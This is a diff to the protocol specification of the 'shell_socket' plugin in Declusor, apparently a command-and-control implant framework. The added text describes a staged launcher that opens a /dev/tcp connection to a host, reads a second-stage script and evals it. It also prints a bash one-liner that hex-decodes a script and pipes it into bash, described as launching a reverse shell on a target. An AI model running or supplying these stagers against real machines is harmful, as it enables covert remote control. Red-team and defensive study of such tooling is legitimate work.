@@ -1,6 +1,6 @@
 # Declusor `shell_socket` Protocol Specification
 
-This document specifies the wire protocol, framing format, ephemeral envelope mechanism, and session lifecycle for the `shell_socket` transport plugin in Declusor.
+This document specifies the wire protocol, framing format, ephemeral envelope mechanism, and session lifecycle for the `shell_socket` implant plugin in Declusor.
 
 ## Protocol Architecture & Framing Mode
 
@@ -54,13 +54,18 @@ The server monitors the incoming stream, immediately yielding output chunks to t
 
 ## Client Bootstrap & Launcher Delivery
 
-The `shell_socket` client bootstrap script is prepared through a 3-step pipeline:
+`shell_socket` supports both **Staged** (default) and **Stageless** delivery and exposes all official routes except `eval`:
 
-1. **Template Interpolation**: Injects server host, port, and acknowledgment token into `shell_socket_client.sh`.
+- **Staged Mode (`LauncherKind.STAGED`, default)**: Emits `shell_socket_stager.sh` (~85-95 bytes, Bash 3.2+), which opens FD 3 to `/dev/tcp/<host>/<port>`, reads a NUL-terminated Stage 1 script delivered by `bootstrap_stage1()`, and runs `eval "$c"`.
+- **Stageless Mode (`LauncherKind.STAGELESS`)**: Embeds the full Stage 1 client directly in the launcher.
+
+Stage 1 is prepared through a 3-step pipeline:
+
+1. **Template Interpolation**: Injects `$DECLUSOR_HOST`, `$DECLUSOR_PORT`, and `$DECLUSOR_TRANSPORT_CONNECTOR` (rejecting custom connectors that do not manage FD 3 safely or contain NUL bytes) into `shell_socket_client.sh`. There is no static ACK token embedded in the launcher; each transaction carries its own ephemeral nonce.
 2. **Hex Payload Encoding**: Encodes the rendered script into hexadecimal ASCII bytes, avoiding newline and quote escaping across different shell environments.
 3. **Self-Contained Subshell Wrapper**: Delivers the launcher in a `LauncherDelivery` envelope configured with `ShellSocketRuntime.DEFAULT_WRAPPER_TEMPLATE`:
    ```bash
-    bash -c 'printf "%s" "$1" | while IFS= read -r -n2 byte; do printf "%b" "\\x$byte"; done | bash' _ '$DECLUSOR_SCRIPT'
+   bash -c 'printf "%s" "$1" | while IFS= read -r -n2 byte; do printf "%b" "\\x$byte"; done | bash' _ '$DECLUSOR_SCRIPT'
    ```
    Pasting this command into any target terminal decodes and executes the reverse shell client inside an isolated subshell.
 
